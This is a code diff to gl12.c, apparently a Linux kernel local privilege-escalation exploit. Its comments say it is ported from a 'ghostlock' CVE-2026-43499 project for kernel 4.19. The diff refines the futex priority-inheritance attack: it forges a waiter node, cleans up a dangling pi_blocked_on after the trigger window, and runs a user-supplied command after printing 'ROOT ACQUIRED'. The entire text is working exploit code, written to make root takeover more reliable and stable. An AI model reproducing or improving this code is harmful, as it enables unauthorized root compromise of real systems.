@@ -1,0 +1,99 @@
+diff --git a/src/core/gl12.c b/src/core/gl12.c
+index 7e7e372..3073eb6 100644
+--- a/src/core/gl12.c
++++ b/src/core/gl12.c
+@@ -61,6 +61,7 @@ static uint64_t g_text, g_cur;
+ static uint64_t g_pc, g_right, g_lock, g_task;
+ static uint64_t g_fake_lock, g_zero_val, g_zero_tgt, g_my_cred;
+ static int g_probe;
++static int g_root_ok;
+ 
+ struct fset { int L, L2, M1, M2, Bf, K; volatile int cl_req, cl_done, cl_ret; };
+ static struct fset *g_fs;
+@@ -831,17 +832,26 @@ static void *w_thr(void *a)
+     g_w_stamped = 1;
+     __sync_synchronize();
+ 
+-    /* BARE SPIN — no syscalls after the stamp.
++    /* After the stamp: pure user-space spin waiting for stage_cleanup()'s
++     * request, then drop this task's dangling pi_blocked_on by blocking on
++     * this stage's K PI futex with a timeout (remove_waiter() exit inside
++     * futex_lock_pi, cl_ret == -ETIMEDOUT).
+      *
+-     * markf() does open/write/fsync/close and dangle_drop() does lock_pi_to()
+-     * (futex syscall).  Each syscall pushes kernel stack frames deeper than
+-     * WAITER_DEPTH (0x328), clobbering the stamped waiter.  The upstream
+-     * thyme project's w_thr ends with a bare for(;;) __sync_synchronize()
+-     * for the same reason.
+-     *
+-     * W holds Bf+M2 forever and its L waiter is dangling — nothing to clean up.
+-     * All diagnostic marks go in run_stage (different thread, different stack). */
+-    for (;;) __sync_synchronize();
++     * The spin before the request makes no syscalls: any syscall pushes
++     * kernel stack frames deeper than WAITER_DEPTH (0x328) and would clobber
++     * the stamped waiter (markf() does open/write/fsync/close, dangle_drop()
++     * does lock_pi_to()).  dangle_drop() runs only after the trigger window,
++     * when the forged node is no longer needed.  Ported from
++     * Repobor/ghostlock-cve-2026-43499-4.19-thyme's gl12.c. */
++    {
++        int seen = 0;
++        for (;;) {
++            if (fs->cl_req != seen) {
++                seen = fs->cl_req;
++                dangle_drop(fs);
++            }
++        }
++    }
+     return NULL;
+ }
+ 
+@@ -961,12 +971,18 @@ static int run_stage(uint64_t pc, uint64_t right)
+ 
+     g_hb_go = 1; __sync_synchronize();
+     mark("go");
+-    /* H_B blocks in futex_lock_pi(Bf) forever; the rb_erase_cached write
+-     * happens synchronously inside that call.  W is in a bare spin holding
+-     * Bf+M2 forever — no cleanup needed (matches upstream thyme).  No stage_cleanup
+-     * on the success path: W's kernel stack must stay pristine. */
++    /* H_B blocks in futex_lock_pi(Bf) forever (Bf stays owned by W); the
++     * rb_erase_cached write happens synchronously inside that call.  Wait
++     * out the trigger window, then have W drop its stale pi_blocked_on so
++     * this stage leaves nothing the kernel can walk later.  Fail the stage
++     * unless W confirmed the cleanup (cal-ret == -ETIMEDOUT => remove_waiter
++     * exit inside futex_lock_pi).  Ported from thyme/alioth gl12.c. */
+     ms(300);
+     markf("post-go hb_done=%d hb_ret=%d", g_hb_done, g_hb_ret);
++    {
++        int cr = stage_cleanup(g_fs);
++        if (cr != 0) { markf("post-go-cleanup-failed=%d", cr); return 3; }
++    }
+     return 0;
+ }
+ 
+@@ -1335,6 +1351,7 @@ static void run_probe_modes(void)
+ 
+     /* For modes that fall through (31), run command if given */
+     if (g_probe == 31) {
++        g_root_ok = 1;
+         printf("[+] ROOT ACQUIRED\n");
+         show_ids("final");
+     }
+@@ -1400,10 +1417,15 @@ int main(int argc, char **argv)
+     /* Run probe modes */
+     run_probe_modes();
+ 
+-    /* For rootd3 (mode 31) with argv[2], run command */
+-    if (g_probe == 31 && argc > 2) {
++    /* For rootd3 (mode 31) with argv[2], run command only when every root
++     * stage verified; never hand off to setuproot after a failed stage. */
++    if (g_probe == 31 && g_root_ok && argc > 2) {
+         exec_root_cmd(argv[2]);
+     }
+ 
++    /* Leave normally: each stage's W has already dropped its dangling
++     * pi_blocked_on via stage_cleanup.  (Same exit path as thyme's
++     * main-exit; keeping the process alive was only the old workaround.) */
++    mark("main-exit");
+     return 0;
+ }
+\ No newline at end of file
